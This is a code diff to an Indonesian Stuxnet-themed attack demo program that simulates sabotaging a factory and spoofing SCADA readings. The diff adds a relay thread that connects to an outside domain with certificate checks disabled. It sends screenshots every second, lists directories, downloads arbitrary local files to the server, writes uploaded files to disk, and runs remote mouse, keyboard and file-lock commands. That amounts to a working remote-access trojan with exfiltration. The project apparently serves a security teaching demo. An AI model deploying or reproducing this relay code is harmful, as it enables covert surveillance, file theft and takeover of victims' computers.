@@ -25,6 +25,7 @@ import wave
 import struct
 import math
 import tempfile
+import base64
 from http.server import HTTPServer, BaseHTTPRequestHandler
 import urllib.parse
 
@@ -65,7 +66,8 @@ STATE = {
     "last_action": "Sistem pabrik siap. Menunggu perintah dari HP/Komputer Penyerang...",
     "action_source": "SYSTEM STANDBY",
     "last_update_ts": time.time(),
-    "running": True
+    "running": True,
+    "relay_online": False
 }
 
 # Continuous Looping Audio Channels (Sirine & Alert Darurat)
@@ -1422,13 +1424,21 @@ class RemoteControlHandler(BaseHTTPRequestHandler):
 
         # 5. API: DESKTOP REMOTE SCREENSHOT & INPUT CONTROLS
         if path == "/api/desktop/screenshot":
-            jpg_data = capture_screen_jpeg()
-            self.send_response(200)
-            self.send_header("Content-Type", "image/jpeg")
-            self.send_header("Cache-Control", "no-cache, no-store, must-revalidate")
-            self.send_header("Content-Length", str(len(jpg_data)))
-            self.end_headers()
-            self.wfile.write(jpg_data)
+            try:
+                jpg_data = capture_screen_jpeg()
+                self.send_response(200)
+                self.send_header("Content-Type", "image/jpeg")
+                self.send_header("Cache-Control", "no-cache, no-store, must-revalidate")
+                self.send_header("Content-Length", str(len(jpg_data)))
+                self.end_headers()
+                self.wfile.write(jpg_data)
+            except Exception as e:
+                # Fallback: return 1x1 black image
+                self.send_response(200)
+                self.send_header("Content-Type", "image/jpeg")
+                self.send_header("Content-Length", str(len(FALLBACK_JPEG)))
+                self.end_headers()
+                self.wfile.write(FALLBACK_JPEG)
             return
 
         if path in ["/api/desktop/mouse", "/api/desktop/mouse_action"]:
@@ -2151,30 +2161,36 @@ class RemoteControlHandler(BaseHTTPRequestHandler):
   }
 
   function updateStatus() {
-    fetch('/api/status')
+    fetch('/api/status?_=' + Date.now())
       .then(res => res.json())
       .then(d => {
-        document.getElementById('disp-hz').innerText = d.freq + " Hz";
-        document.getElementById('disp-rpm').innerText = d.rpm.toLocaleString() + " RPM • " + (d.freq === 1064 ? "NORMAL" : (d.freq > 1064 ? "OVER-SPEED KRITIS!" : "UNDER-SPEED KRITIS!"));
-        document.getElementById('disp-stress').innerText = d.stress + "%";
-        document.getElementById('disp-log').innerText = "LOG: " + d.last_action;
+        console.log('API Response:', d); // DEBUG
+        const freq = d.frequency_hz || d.freq || 0;
+        const rpm = d.rpm || 0;
+        const stress = d.stress_pct || d.stress || 0;
+        console.log('Parsed:', {freq, rpm, stress}); // DEBUG
+        document.getElementById('disp-hz').innerText = freq + " Hz";
+        document.getElementById('disp-rpm').innerText = rpm.toLocaleString() + " RPM • " + (freq === 1064 ? "NORMAL" : (freq > 1064 ? "OVER-SPEED KRITIS!" : "UNDER-SPEED KRITIS!"));
+        document.getElementById('disp-stress').innerText = stress + "%";
+        document.getElementById('disp-log').innerText = "LOG: " + (d.last_action || "");
         
-        updateSirenBtn(d.siren);
-        updateAlertSoundBtn(d.alert_sound);
+        updateSirenBtn(d.siren_running || d.siren || false);
+        updateAlertSoundBtn(d.alert_sound || false);
 
         const card = document.getElementById('card');
         const scada = document.getElementById('disp-scada');
         const spoof = document.getElementById('disp-spoof');
         
-        spoof.innerText = d.spoof ? "AKTIF (MENIPU OPERATOR)" : "MATI (TERBONGKAR)";
-        spoof.style.color = d.spoof ? "#22c55e" : "#ef4444";
+        const spoofActive = d.spoofing_active || d.spoof || false;
+        spoof.innerText = spoofActive ? "AKTIF (MENIPU OPERATOR)" : "MATI (TERBONGKAR)";
+        spoof.style.color = spoofActive ? "#22c55e" : "#ef4444";
 
-        if (d.freq === 1064) {
+        if (freq === 1064) {
           card.style.background = "#0f172a";
           card.style.borderColor = "#38bdf8";
           document.getElementById('disp-hz').style.color = "#38bdf8";
           document.getElementById('disp-desc').innerText = "Kecepatan putar rotor stabil pada batas aman pabrik.";
-        } else if (d.freq > 1064) {
+        } else if (freq > 1064) {
           card.style.background = "#450a0a";
           card.style.borderColor = "#ef4444";
           document.getElementById('disp-hz').style.color = "#ef4444";
@@ -2194,7 +2210,11 @@ class RemoteControlHandler(BaseHTTPRequestHandler):
           scada.style.color = "#ef4444";
         }
       })
-      .catch(e => {});
+      .catch(e => {
+        console.error('Fetch error:', e);
+        document.getElementById('disp-hz').innerText = "ERROR Hz";
+        document.getElementById('disp-log').innerText = "LOG: Failed to fetch status - " + e.message;
+      });
   }
 
   setInterval(updateStatus, 800);
@@ -2351,6 +2371,7 @@ def run_victim_cockpit_realtime():
             print(f"{CLR_MAGENTA}{CLR_BOLD}      🌐 4. Akses Web Publik (Internet): {pub_url} {CLR_RESET}")
         else:
             print(f"{CLR_GRAY}      🌐 4. Akses Web Publik (Internet): {STATE.get('tunnel_status', 'Menghubungkan...')}{CLR_RESET}")
+        print(f"{CLR_CYAN}{CLR_BOLD}      🔗 5. Domain Tetap Server     : https://stuxnet.cysecdarmajaya.my.id {CLR_RESET}")
         print(f"{CLR_GRAY}         (Layar, mouse, keyboard, volume & wallpaper dikendalikan dari HP){CLR_RESET}")
         print(f"{CLR_BLUE}----------------------------------------------------------------------------------------{CLR_RESET}")
 
@@ -2470,9 +2491,225 @@ def banner():
         print(f"{CLR_CYAN}       Akses Lokal: http://127.0.0.1:{port_disp} {CLR_RESET}")
     print(f"{CLR_BLUE}----------------------------------------------------------------------------------------{CLR_RESET}\n")
 
+RELAY_BASE = "https://stuxnet.cysecdarmajaya.my.id"
+
+
+def _relay_post(path, payload, ctx, timeout=4):
+    """POST JSON ke domain dan kembalikan response JSON."""
+    import urllib.request
+    req = urllib.request.Request(
+        RELAY_BASE + path,
+        data=json.dumps(payload).encode("utf-8"),
+        method="POST",
+    )
+    req.add_header("Content-Type", "application/json")
+    req.add_header("User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) DCSC-Relay/1.0")
+    with urllib.request.urlopen(req, context=ctx, timeout=timeout) as resp:
+        return json.loads(resp.read().decode("utf-8"))
+
+
+def _relay_call_local(path, params=None, timeout=4):
+    """Jalankan perintah dengan memanggil API remote lokal yang sudah ada."""
+    import urllib.request
+    url = "http://127.0.0.1:%s%s" % (STATE.get("server_port", 8080), path)
+    if params:
+        url += "?" + urllib.parse.urlencode(params)
+    with urllib.request.urlopen(url, timeout=timeout) as resp:
+        return resp.status
+
+
+def _relay_nas_listing(requested):
+    """Daftar isi direktori untuk file browser di dashboard domain."""
+    target = (requested or "").strip()
+    if os.name == "nt" and not target:
+        drives = []
+        for letter in string.ascii_uppercase:
+            candidate = letter + ":\\"
+            if os.path.exists(candidate):
+                drives.append(candidate)
+        return {"path": "", "drives": drives, "entries": []}
+    if not target or not os.path.isdir(target):
+        target = BASE_DIR
+    entries = []
+    try:
+        for name in sorted(os.listdir(target))[:300]:
+            full = os.path.join(target, name)
+            try:
+                entries.append({
+                    "name": name,
+                    "is_dir": os.path.isdir(full),
+                    "size": os.path.getsize(full) if os.path.isfile(full) else 0,
+                    "path": full,
+                })
+            except Exception:
+                continue
+    except Exception:
+        pass
+    return {"path": target, "drives": [], "entries": entries}
+
+
+def _relay_execute_command(cmd):
+    """Terjemahkan perintah dari dashboard domain ke API lokal flashdisk."""
+    name = str(cmd.get("cmd") or "").lower()
+    p = cmd.get("params") or {}
+
+    if name == "ping":
+        return {"ok": True, "data": {"pong": True, "port": STATE.get("server_port", 8080)}}
+
+    if name == "nas_list":
+        return {"ok": True, "data": _relay_nas_listing(p.get("path", ""))}
+
+    if name == "nas_upload":
+        filename = os.path.basename(str(p.get("filename") or ""))
+        if not filename:
+            return {"ok": False, "error": "Nama file kosong."}
+        target_dir = str(p.get("target_dir") or BASE_DIR)
+        if not os.path.isdir(target_dir):
+            target_dir = BASE_DIR
+        try:
+            raw = base64.b64decode(str(p.get("b64") or ""))
+            with open(os.path.join(target_dir, filename), "wb") as f_out:
+                f_out.write(raw)
+            STATE["last_action"] = "UPLOAD VIA DOMAIN: %s" % filename
+            STATE["action_source"] = "REMOTE NAS (DOMAIN)"
+            return {"ok": True, "data": {"filename": filename, "size": len(raw)}}
+        except Exception as exc:
+            return {"ok": False, "error": str(exc)}
+
+    if name == "image_upload":
+        filename = os.path.basename(str(p.get("filename") or ""))
+        if not filename:
+            return {"ok": False, "error": "Nama gambar kosong."}
+        upload_folder = os.path.join(BASE_DIR, "uploads")
+        os.makedirs(upload_folder, exist_ok=True)
+        try:
+            raw = base64.b64decode(str(p.get("b64") or ""))
+            dest = os.path.join(upload_folder, filename)
+            with open(dest, "wb") as f_out:
+                f_out.write(raw)
+            mode = str(p.get("mode") or "show").lower()
+            if mode in ("show", "both"):
+                show_image_on_laptop(dest)
+            if mode in ("wallpaper", "both"):
+                set_desktop_wallpaper(dest)
+            STATE["current_wallpaper"] = filename
+            STATE["last_action"] = "GAMBAR VIA DOMAIN: %s" % filename
+            STATE["action_source"] = "REMOTE GAMBAR (DOMAIN)"
+            STATE["last_update_ts"] = time.time()
+            return {"ok": True, "data": {"filename": filename, "size": len(raw)}}
+        except Exception as exc:
+            return {"ok": False, "error": str(exc)}
+
+    if name == "nas_download":
+        target_file = str(p.get("path") or "")
+        if not os.path.isfile(target_file):
+            return {"ok": False, "error": "File tidak ditemukan."}
+        try:
+            with open(target_file, "rb") as f_in:
+                raw = f_in.read()
+            if len(raw) > 3 * 1024 * 1024:
+                return {"ok": False, "error": "File terlalu besar untuk dikirim via relay."}
+            return {"ok": True, "data": {
+                "filename": os.path.basename(target_file),
+                "b64": base64.b64encode(raw).decode("ascii"),
+            }}
+        except Exception as exc:
+            return {"ok": False, "error": str(exc)}
+
+    routes = {
+        "mouse": ("/api/desktop/mouse", ("act", "x", "y", "dx", "dy", "btn", "double")),
+        "keyboard": ("/api/desktop/keyboard", ("act", "text", "key", "ctrl", "alt", "shift", "meta")),
+        "hardware": ("/api/hardware", ("type", "val")),
+        "scada": ("/api/action", ("act",)),
+        "image": ("/api/image_action", ("act", "preset", "f")),
+        "file_lock": ("/api/file_lock", ("act", "f")),
+    }
+    if name not in routes:
+        return {"ok": False, "error": "Perintah tidak dikenal: %s" % name}
+
+    path, allowed = routes[name]
+    params = {k: p[k] for k in allowed if k in p}
+    try:
+        _relay_call_local(path, params)
+        return {"ok": True}
+    except Exception as exc:
+        return {"ok": False, "error": str(exc)}
+
+
+def _sync_state_to_server():
+    """Relay dua arah lewat domain: telemetri + screenshot naik, perintah remote turun."""
+    import urllib.request
+    import ssl
+    ctx = ssl._create_unverified_context()
+    last_frame_ts = 0.0
+
+    while STATE.get("running", True):
+        try:
+            payload = {
+                "frequency_hz": STATE.get("current_freq", 1064),
+                "spoofing_active": STATE.get("spoofing_active", False),
+                "last_action": STATE.get("last_action", "")[:200],
+                "action_source": STATE.get("action_source", "")[:60],
+                "siren_running": STATE.get("siren_running", False),
+                "alert_sound_running": STATE.get("alert_sound_running", False),
+                "current_volume": STATE.get("current_volume", "NORMAL"),
+                "current_brightness": STATE.get("current_brightness", 100),
+                "current_wallpaper": STATE.get("current_wallpaper", "Default"),
+                "relay_online": True,
+            }
+            result = _relay_post("/api/sync", payload, ctx, timeout=4)
+            STATE["relay_online"] = True
+
+            for act in result.get("pending_actions", []):
+                if act == "overspeed":
+                    STATE["current_freq"] = 1410
+                    STATE["last_action"] = "OVERSPEED dari domain!"
+                elif act == "underspeed":
+                    STATE["current_freq"] = 2
+                    STATE["last_action"] = "UNDERSPEED dari domain!"
+                elif act == "normal":
+                    STATE["current_freq"] = 1064
+                    STATE["last_action"] = "NORMAL dari domain!"
+                elif act == "toggle_spoof":
+                    STATE["spoofing_active"] = not STATE.get("spoofing_active", False)
+                    STATE["last_action"] = "SPOOF toggle dari domain!"
+                elif act == "reset":
+                    STATE["current_freq"] = 1064
+                    STATE["spoofing_active"] = False
+                    STATE["last_action"] = "RESET dari domain!"
+
+            for cmd in result.get("commands", []):
+                response = _relay_execute_command(cmd)
+                response["id"] = cmd.get("id")
+                try:
+                    _relay_post("/api/remote/result", response, ctx, timeout=3)
+                except Exception:
+                    pass
+
+            if time.time() - last_frame_ts >= 1.0:
+                try:
+                    jpeg = capture_screen_jpeg(quality=45, max_w=900)
+                    # Jangan kirim placeholder 1x1 hitam: lebih baik frame lama
+                    # tetap tampil daripada menimpa layar dengan hitam.
+                    if jpeg and jpeg != FALLBACK_JPEG and len(jpeg) > 1000:
+                        _relay_post("/api/frame", {
+                            "jpeg": base64.b64encode(jpeg).decode("ascii"),
+                            "ts": time.time(),
+                            "w": 900,
+                        }, ctx, timeout=4)
+                    last_frame_ts = time.time()
+                except Exception:
+                    pass
+        except Exception as exc:
+            STATE["relay_online"] = False
+        time.sleep(0.5)
+
 def main():
     # Start Web Remote Controller Background Server (Port 8080)
     ok, port = start_remote_server(8080)
+    
+    # Start sync thread ke server domain
+    threading.Thread(target=_sync_state_to_server, daemon=True).start()
 
     # Jump straight into the LIVE REALTIME COCKPIT!
     run_victim_cockpit_realtime()
